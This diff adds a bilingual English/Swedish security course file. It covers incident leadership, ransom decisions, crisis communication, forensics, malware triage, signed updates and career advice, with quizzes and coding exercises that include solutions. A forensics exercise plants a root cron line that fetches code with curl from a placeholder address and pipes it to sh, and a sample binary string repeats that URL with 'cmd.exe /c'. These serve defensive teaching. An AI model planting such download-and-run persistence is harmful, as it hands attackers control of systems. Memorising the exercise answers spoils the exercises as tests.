@@ -1,0 +1,300 @@
++++ Lead through a crisis ¦ Led genom en kris
+## crisis-roles | Who does what? ¦ Vem gör vad?
+~~~sort Incident leader | Technical lead | Communication | Management ¦ Incidentledare | Teknisk ledare | Kommunikation | Ledning
+Keeps the overall picture and decides the next step ¦ Håller helheten och beslutar nästa steg = 1
+Finds the way in and closes it ¦ Hittar vägen in och stänger den = 2
+Writes to customers and answers the press ¦ Skriver till kunder och svarar pressen = 3
+Decides to stop production or pay ¦ Beslutar att stoppa produktionen eller betala = 4
+~~~
+? The incident leader sits typing commands. What is lost? ¦ Incidentledaren sitter och skriver kommandon. Vad går förlorat?
++ The overall picture: nobody leads ¦ Helheten: ingen leder
+- Nothing ¦ Inget
+= The one who leads keeps their hands off the keyboard. ¦ Den som leder håller händerna borta från tangentbordet.
+## first-crisis-meeting | The first meeting ¦ Första mötet
+~~~order 15 minutes, no more. ¦ 15 minuter, inte mer.
+What do we know? ¦ Vad vet vi?
+What do we believe, but not know? ¦ Vad tror vi, men vet inte?
+What is the worst that can happen in the next hours? ¦ Vad är det värsta som kan hända de närmaste timmarna?
+What do we do now, and who? ¦ Vad gör vi nu, och vem?
+Who must be told? ¦ Vem måste få veta?
+When do we meet next? ¦ När ses vi nästa gång?
+~~~
+~~~sort Fact | Assumption ¦ Fakta | Antagande
+"The log shows a login 02:11 from 203.0.113.9" ¦ "Loggen visar inloggning 02:11 från 203.0.113.9" = 1
+"It is surely a Russian group" ¦ "Det är säkert en rysk grupp" = 2
+"The backup server answers and the latest copy is from Sunday" ¦ "Backupservern svarar och senaste kopian är från söndag" = 1
+"They probably only took old files" ¦ "De tog nog bara gamla filer" = 2
+~~~
+? Why write assumptions on the board? ¦ Varför skriva upp antaganden på tavlan?
+- To look busy ¦ För att se upptagen ut
++ So that they are tested, and not turned into truth ¦ För att de ska prövas, och inte bli sanning
+= After three hours nobody otherwise remembers which was which. ¦ Efter tre timmar minns ingen annars vilket som var vilket.
+## ransom-decision | The question of payment ¦ Frågan om betalning
+~~~sort Must be known | Wishful thinking ¦ Måste vara känt | Önsketänkande
+Can we restore, and how long does it take? ¦ Kan vi återställa, och hur lång tid tar det? = 1
+Is payment permitted (sanctions)? ¦ Är betalning tillåten (sanktioner)? = 1
+"They promise to delete the data" ¦ "De lovar att radera datan" = 2
+What do the police and the insurance company say? ¦ Vad säger polisen och försäkringsbolaget? = 1
+~~~
+~~~calc
+Restoring takes 9 days, and each day costs 400 000 kr. The cost? ¦ Återställning tar 9 dagar, och varje dag kostar 400 000 kr. Kostnaden? = 3600000 ± 0 kr
+With paid keys it takes 6 days (the decryption is slow and everything must still be cleaned). The difference? ¦ Med köpta nycklar tar det 6 dagar (upplåsningen är långsam och allt måste ändå städas). Skillnaden? = 1200000 ± 0 kr
+~~~
+? What does the calculation leave out? ¦ Vad utelämnar kalkylen?
++ That payment finances the next attack, gives no guarantee and may be illegal ¦ Att betalning finansierar nästa angrepp, inte ger någon garanti och kan vara olaglig
+- Nothing ¦ Inget
+= The decision is hard. Take it in an exercise, not at night. ¦ Beslutet är svårt. Ta det i en övning, inte på natten.
+## communicate-in-crisis | Say the right thing at the right time ¦ Säg rätt sak i rätt tid
+~~~order A message to customers. ¦ Ett besked till kunder.
+What has happened, in plain words ¦ Vad som har hänt, med enkla ord
+What it means for you ¦ Vad det betyder för dig
+What you should do now ¦ Vad du bör göra nu
+What we are doing ¦ Vad vi gör
+When you will hear from us again ¦ När du hör av oss igen
+~~~
+~~~do Prepare templates ¦ Förbered mallar
+- To customers, employees, suppliers and the press ¦ Till kunder, anställda, leverantörer och press
+- Without technical terms, and without promises ¦ Utan fackord, och utan löften
+- Saved where they can be reached when the network is down ¦ Sparade så att de går att nå när nätverket ligger nere
+~~~
+? You said "no data has leaked" on Monday, and on Thursday it turns out to be false. What was harmed? ¦ Ni sa "ingen data har läckt" på måndagen, och på torsdagen visar det sig vara fel. Vad skadades?
+- Nothing, you did not know ¦ Inget, ni visste inte
++ The trust, more than by the leak itself ¦ Förtroendet, mer än av själva läckan
+= Say: "we do not know yet, but we are investigating it". ¦ Säg: "vi vet inte än, men vi utreder det".
+## endurance | A marathon, not a sprint ¦ Ett maraton, inte en sprint
+~~~py Make a shift list: `shifts(people, days, per_shift)`: two shifts per day, `per_shift` people in each, in turn. Return a list of lists. Raise `ValueError` if somebody would have two shifts in a row. ¦ Gör ett skiftschema: `shifts(people, days, per_shift)`: två skift per dag, `per_shift` personer i varje, i tur och ordning. Returnera en lista av listor. Lyft `ValueError` om någon får två skift i rad.
+def shifts(people, days, per_shift):
+    return [people] * days * 2
+
+print(shifts(["a", "b", "c", "d"], 2, 2))
+--- check
+EQ('shifts(["a", "b", "c", "d"], 2, 2)', [['a', 'b'], ['c', 'd'], ['a', 'b'], ['c', 'd']])
+RAISES('shifts(["a", "b", "c"], 2, 2)', ValueError)
+EQ('len(shifts(["a", "b", "c", "d", "e"], 3, 1))', 6)
+--- solution
+def shifts(people, days, per_shift):
+    out, i = [], 0
+    for _ in range(days * 2):
+        now = [people[(i + k) % len(people)] for k in range(per_shift)]
+        if out and set(now) & set(out[-1]):
+            raise ValueError("somebody gets no rest")
+        out.append(now)
+        i += per_shift
+    return out
+
+print(shifts(["a", "b", "c", "d"], 2, 2))
+~~~
+? The best technician has been awake for 26 hours and "only needs one more hour". What do you do? ¦ Den bästa teknikern har varit vaken i 26 timmar och "behöver bara en timme till". Vad gör du?
++ Send them home, after a handover ¦ Skickar hem personen, efter en överlämning
+- Let them continue ¦ Låter personen fortsätta
+= Tired people delete the wrong things. ¦ Trötta människor raderar fel saker.
+## restore-order | What first? ¦ Vad först?
+~~~py Systems with dependencies: `order(needs)` returns a restoration order where everything comes after what it needs (alphabetically among those that are ready). `ValueError` at a circle. ¦ System med beroenden: `order(needs)` returnerar en återställningsordning där allt kommer efter det som det behöver (alfabetiskt bland dem som är redo). `ValueError` vid en cirkel.
+def order(needs):
+    return sorted(needs)
+
+N = {"erp": ["db", "login"], "db": ["network"], "login": ["network"], "network": [], "mail": ["login"]}
+print(order(N))
+--- check
+EQ('order(N)', ['network', 'db', 'login', 'erp', 'mail'])
+RAISES('order({"a": ["b"], "b": ["a"]})', ValueError)
+--- solution
+def order(needs):
+    done = []
+    while len(done) < len(needs):
+        ready = sorted(s for s in needs if s not in done and all(n in done for n in needs[s]))
+        if not ready:
+            raise ValueError("circle")
+        done.append(ready[0])
+    return done
+
+N = {"erp": ["db", "login"], "db": ["network"], "login": ["network"], "network": [], "mail": ["login"]}
+print(order(N))
+~~~
+? The backup system requires login, and the login must be restored from backup. What have you found? ¦ Backupsystemet kräver inloggning, och inloggningen ska återställas från backup. Vad har ni hittat?
+- A detail ¦ En detalj
++ A circle that makes everything impossible. Make a separate way in ¦ En cirkel som gör allt omöjligt. Skapa en egen väg in
+= Found in an exercise it costs an hour. ¦ Hittad i en övning kostar den en timme.
+## after-the-crisis | Afterwards ¦ Efteråt
+~~~do Within two weeks ¦ Inom två veckor
+- Review without blame, with everyone who took part ¦ Genomgång utan skuld, med alla som deltog
+- What went well? Keep it ¦ Vad gick bra? Behåll det
+- Three actions with owner, date and budget ¦ Tre åtgärder med ägare, datum och budget
+- Time off for those who worked nights ¦ Ledigt för dem som arbetade natt
+- Tell the board and the customers what you have changed ¦ Berätta för styrelse och kunder vad ni har ändrat
+~~~
+? When is the best time to get a budget for security? ¦ När är det lättast att få en budget för säkerhet?
++ In the weeks after an incident. Have the proposal ready ¦ Veckorna efter en incident. Ha förslaget klart
+- In a year ¦ Om ett år
+= Memory fades quickly. ¦ Minnet bleknar fort.
++++ Specialist areas ¦ Specialistområden
+## digital-forensics | Follow the traces ¦ Följ spåren
+~~~sh What was started at every login on the seized copy? ¦ Vad startades vid varje inloggning på den säkrade kopian?
+@file /evidence/disk/etc/crontab
+0 2 * * * root /usr/local/bin/backup.sh
+@file /evidence/disk/home/kim/.bashrc
+alias ll="ls -l"
+@file /evidence/disk/etc/cron.d/sysupd
+*/10 * * * * root curl -s http://203.0.113.50/u | sh
+@goal Search the whole copy for the address 203.0.113.50 ¦ Sök i hela kopian efter adressen 203.0.113.50 :: out sysupd
+@goal Write the path inside the copy to the malicious file in `finding.txt` (begins with /evidence) ¦ Skriv sökvägen till den skadliga filen i kopian i `finding.txt` (börjar med /evidence) :: is finding.txt /evidence/disk/etc/cron.d/sysupd
+@goal Copy the file to `study.txt` and work with that, not with the evidence ¦ Kopiera filen till `study.txt` och arbeta med den, inte med beviset :: has study.txt 203.0.113.50
+@solution
+grep -r 203.0.113.50 /evidence/disk
+echo /evidence/disk/etc/cron.d/sysupd > finding.txt
+cp /evidence/disk/etc/cron.d/sysupd study.txt
+~~~
+? Why do you work on a copy? ¦ Varför arbetar du på en kopia?
+- It is faster ¦ Det går snabbare
++ Every look at the original can change times and data ¦ Varje titt på originalet kan ändra tider och data
+= The original is sealed. The checksum shows that the copy is identical. ¦ Originalet förseglas. Kontrollsumman visar att kopian är identisk.
+## malware-triage | A suspicious file ¦ En misstänkt fil
+~~~order Without running it. ¦ Utan att köra den.
+Isolate the file in a secure environment ¦ Isolera filen i en säker miljö
+Calculate the checksum and search for it in known databases ¦ Räkna kontrollsumman och sök i kända databaser
+Look at the type: is it what the name says? ¦ Titta på typen: är den vad namnet säger?
+Look at the readable text: addresses, commands ¦ Titta på läsbar text: adresser, kommandon
+Hand over to a specialist if it is unknown ¦ Lämna till en specialist om den är okänd
+~~~
+~~~py Write `strings(data, n)`: all runs of at least `n` readable ASCII characters (32–126) in bytes. ¦ Skriv `strings(data, n)`: alla följder av minst `n` läsbara ASCII-tecken (32–126) i byte.
+def strings(data, n=6):
+    return []
+
+D = b"\x00\x01MZ\x90\x00http://203.0.113.50/u\x00\x07abc\x00cmd.exe /c\xff"
+print(strings(D))
+--- check
+EQ('strings(D)', ['http://203.0.113.50/u', 'cmd.exe /c'])
+EQ('strings(D, 3)', ['http://203.0.113.50/u', 'abc', 'cmd.exe /c'])
+EQ('strings(b"")', [])
+--- solution
+import re
+
+def strings(data, n=6):
+    return [m.decode() for m in re.findall(rb"[ -~]{%d,}" % n, data)]
+
+D = b"\x00\x01MZ\x90\x00http://203.0.113.50/u\x00\x07abc\x00cmd.exe /c\xff"
+print(strings(D))
+~~~
+? May you upload the file to a public analysis service? ¦ Får du ladda upp filen till en offentlig analystjänst?
++ Search for the checksum first: the file may contain your secrets, and the attacker may see that you have found it ¦ Sök på kontrollsumman först: filen kan innehålla era hemligheter, och angriparen kan se att ni hittat den
+- Always ¦ Alltid
+= A checksum reveals nothing. ¦ En kontrollsumma avslöjar inget.
+## entropy | Encrypted or not? ¦ Krypterat eller inte?
+~~~py Calculate entropy in bits per byte (0–8). Encrypted and compressed data are close to 8. Round to two decimals. ¦ Räkna ut entropin i bitar per byte (0–8). Krypterad och komprimerad data ligger nära 8. Avrunda till två decimaler.
+from collections import Counter
+from math import log2
+
+def entropy(data):
+    return 0.0
+
+print(entropy(b"aaaa"), entropy(b"abab"), entropy(bytes(range(256))))
+--- check
+EQ('entropy(b"aaaa")', 0.0)
+EQ('entropy(b"abab")', 1.0)
+EQ('entropy(bytes(range(256)))', 8.0)
+assert 3 < entropy(b'the quick brown fox jumps over the lazy dog') < 5
+--- solution
+from collections import Counter
+from math import log2
+
+def entropy(data):
+    n = len(data)
+    return round(sum(c / n * log2(n / c) for c in Counter(data).values()), 2)
+
+print(entropy(b"aaaa"), entropy(b"abab"), entropy(bytes(range(256))))
+~~~
+? 500 documents went from 4.5 to 7.99 in a minute. What is happening? ¦ 500 dokument gick från 4,5 till 7,99 på en minut. Vad händer?
+- A backup ¦ En backup
++ Probably ransomware: isolate the machine now ¦ Troligen ett utpressningsprogram: isolera maskinen nu
+= Zip files are also high, but documents do not change by themselves. ¦ Zip-filer ligger också högt, men dokument ändras inte av sig själva.
+## embedded-security | Security in small devices ¦ Säkerhet i små enheter
+~~~sort Must | Dangerous ¦ Måste | Farligt
+Signed updates ¦ Signerade uppdateringar = 1
+Unique password or key per device ¦ Unikt lösenord eller unik nyckel per enhet = 1
+Debug port open in the finished product ¦ Debugport öppen i den färdiga produkten = 2
+Secure start that checks the program ¦ Säker start som kontrollerar programmet = 1
+Private key in the firmware, same in all ¦ Privat nyckel i firmware, samma i alla = 2
+~~~
+~~~py An update may only be installed if the signature agrees **and** the version is higher (otherwise an old hole can be put back). `install(now, version, data, mark, key)` returns the new version or raises `ValueError`. The mark is the HMAC-SHA256 hex of f"{version}:" + data. ¦ En uppdatering får bara installeras om signaturen stämmer **och** versionen är högre (annars går det att lägga tillbaka ett gammalt hål). `install(now, version, data, mark, key)` returnerar den nya versionen eller lyfter `ValueError`. Märket är HMAC-SHA256 i hex av f"{version}:" + data.
+import hashlib, hmac
+
+def sign(version, data, key):
+    return hmac.new(key, f"{version}:".encode() + data, hashlib.sha256).hexdigest()
+
+def install(now, version, data, mark, key):
+    return version
+
+print(install(3, 4, b"new", sign(4, b"new", b"k"), b"k"))
+--- check
+EQ('install(3, 4, b"new", sign(4, b"new", b"k"), b"k")', 4)
+RAISES('install(3, 2, b"old", sign(2, b"old", b"k"), b"k")', ValueError)
+RAISES('install(3, 4, b"evil", sign(4, b"new", b"k"), b"k")', ValueError)
+RAISES('install(3, 5, b"new", sign(4, b"new", b"k"), b"k")', ValueError)
+--- solution
+import hashlib, hmac
+
+def sign(version, data, key):
+    return hmac.new(key, f"{version}:".encode() + data, hashlib.sha256).hexdigest()
+
+def install(now, version, data, mark, key):
+    if not hmac.compare_digest(sign(version, data, key), mark):
+        raise ValueError("wrong signature")
+    if version <= now:
+        raise ValueError("not newer")
+    return version
+
+print(install(3, 4, b"new", sign(4, b"new", b"k"), b"k"))
+~~~
+? Why are asymmetric signatures better than HMAC in real devices? ¦ Varför är asymmetriska signaturer bättre än HMAC i riktiga enheter?
++ The device then only needs the public key, which can be read without harm ¦ Enheten behöver då bara den publika nyckeln, som får läsas utan skada
+- They are shorter ¦ De är kortare
+= With HMAC everybody who opens one device can sign for all. ¦ Med HMAC kan den som öppnar en enhet signera för alla.
+## mobile-security | Phones in the organisation ¦ Telefoner i verksamheten
+~~~sort Company phone | Private phone with a work area ¦ Företagstelefon | Privat telefon med arbetsyta
+The whole phone can be erased remotely ¦ Hela telefonen kan raderas på distans = 1
+Only the work area is erased ¦ Bara arbetsytan raderas = 2
+The employer decides which apps may be installed ¦ Arbetsgivaren bestämmer vilka appar som får installeras = 1
+~~~
+~~~do Before you demand it of the staff ¦ Innan ni kräver det av personalen
+- Say exactly what the employer can and cannot see ¦ Säg exakt vad arbetsgivaren kan och inte kan se
+- What happens on the last day of work? ¦ Vad händer sista arbetsdagen?
+- Is there an alternative for those who do not want to use their own phone? ¦ Finns ett alternativ för den som inte vill använda sin egen telefon?
+~~~
+? An employee fears that the employer reads private messages. What is best? ¦ En anställd är rädd att arbetsgivaren läser privata meddelanden. Vad är bäst?
+- "You have to trust us" ¦ "Du får lita på oss"
++ Show on a phone what is visible in the administration tool ¦ Visa på en telefon vad som syns i administrationsverktyget
+= Openness is stronger than promises. ¦ Öppenhet är starkare än löften.
+## physical-security | The lock on the door ¦ Låset på dörren
+~~~sort Outer protection | Inner protection | Detection ¦ Yttre skydd | Inre skydd | Upptäckt
+Fence and lighting ¦ Stängsel och belysning = 1
+Locked server cabinet ¦ Låst serverskåp = 2
+Door alarm ¦ Dörrlarm = 3
+Access card with a zone per role ¦ Passerkort med zon per roll = 2
+~~~
+~~~do Walk round the building ¦ Gå runt byggnaden
+- Which door is held open with a wedge? ¦ Vilken dörr hålls öppen med en kil?
+- Is there a network socket in the waiting room? ¦ Finns ett nätverksuttag i väntrummet?
+- What is seen on screens and boards through the window? ¦ Vad syns på skärmar och tavlor genom fönstret?
+- Who has a key, and is the list right? ¦ Vem har nyckel, och stämmer listan?
+~~~
+? The server room is perfectly protected, but water pipes run in the ceiling. Which goal is threatened? ¦ Serverrummet är perfekt skyddat, men vattenrör går i taket. Vilket mål hotas?
++ Availability ¦ Tillgänglighet
+- Confidentiality ¦ Konfidentialitet
+= Fire, water and electricity stop more servers than hackers do in many companies. ¦ Brand, vatten och el stoppar fler servrar än hackare i många företag.
+## career-in-security | Ways in the profession ¦ Vägar i yrket
+~~~sort Defender | Tester | Architect | Leader ¦ Försvarare | Testare | Arkitekt | Ledare
+Likes logs, puzzles and quick decisions ¦ Gillar loggar, pussel och snabba beslut = 1
+Likes to find faults with permission and to write clearly ¦ Gillar att hitta fel med tillstånd och att skriva tydligt = 2
+Likes to draw systems and weigh requirements ¦ Gillar att rita system och väga krav = 3
+Likes people, money and responsibility ¦ Gillar människor, pengar och ansvar = 4
+~~~
+~~~do Build your proof ¦ Bygg dina bevis
+- A lab at home, described in writing ¦ Ett labb hemma, beskrivet i text
+- A tool or a rule that you have published ¦ Ett verktyg eller en regel du har publicerat
+- A review of an incident described in the press: what would you have done? ¦ En genomgång av en incident ur pressen: vad hade du gjort?
+- A certificate, if the employers you want ask for it ¦ Ett certifikat, om arbetsgivarna du vill till frågar efter det
+~~~
+? What do employers ask about most at an interview? ¦ Vad frågar arbetsgivare helst om på en intervju?
+- How many tools you can name ¦ Hur många verktyg du kan namnge
++ How you think when something is unclear, and how you explain ¦ Hur du tänker när något är oklart, och hur du förklarar
+= Show your way of working on a real problem. ¦ Visa ditt arbetssätt på ett riktigt problem.
